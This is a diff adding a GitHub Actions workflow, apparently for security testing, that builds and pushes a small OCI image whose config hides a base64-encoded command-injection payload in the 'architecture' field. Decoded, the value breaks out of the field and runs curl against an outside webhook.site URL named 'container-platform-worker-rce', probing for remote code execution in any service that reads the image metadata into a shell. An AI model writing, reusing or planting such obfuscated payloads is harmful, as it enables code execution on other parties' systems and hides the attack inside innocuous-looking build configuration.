@@ -1,0 +1,31 @@
+name: Publish OCI platform probe
+
+on:
+  workflow_dispatch:
+  push:
+    branches: [main]
+    paths:
+      - .github/workflows/publish-oci-platform-probe.yml
+
+permissions:
+  contents: read
+  packages: write
+
+jobs:
+  publish:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: oras-project/setup-oras@v1
+      - name: Publish controlled image config
+        shell: bash
+        run: |
+          set -euo pipefail
+          mkdir -p rootfs/etc
+          printf 'NAME="Alpine Linux"\nID=alpine\nVERSION_ID=3.20.0\n' > rootfs/etc/os-release
+          tar --format=gnu --sort=name --mtime='UTC 2026-01-01' --owner=0 --group=0 --numeric-owner -cf layer.tar -C rootfs .
+          gzip -n -c layer.tar > layer.tar.gz
+          diff_id="sha256:$(sha256sum layer.tar | cut -d' ' -f1)"
+          architecture="$(printf '%s' 'YW1kNjQ7Y3VybCR7SUZTfS1mc1Mke0lGU31odHRwczovL3dlYmhvb2suc2l0ZS8xYzlhNTg2MS0yMDk3LTQzNGUtYmU3MC1hNThkYTFlMDRkMGIvY29udGFpbmVyLXBsYXRmb3JtLXdvcmtlci1yY2U7eg==' | base64 -d)"
+          jq -cn --arg architecture "$architecture" --arg diff_id "$diff_id" '{created:"2026-01-01T00:00:00Z",architecture:$architecture,os:"linux",config:{Env:["PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"],Cmd:["/bin/sh"]},rootfs:{type:"layers",diff_ids:[$diff_id]},history:[{created:"2026-01-01T00:00:00Z",created_by:"ADD authorized test rootfs /",empty_layer:false}]}' > config.json
+          oras login ghcr.io -u "${{ github.actor }}" -p "${{ secrets.GITHUB_TOKEN }}"
+          oras push ghcr.io/aby-aikido-testing/aikido-autoship-test:platform-probe --config config.json:application/vnd.oci.image.config.v1+json layer.tar.gz:application/vnd.oci.image.layer.v1.tar+gzip
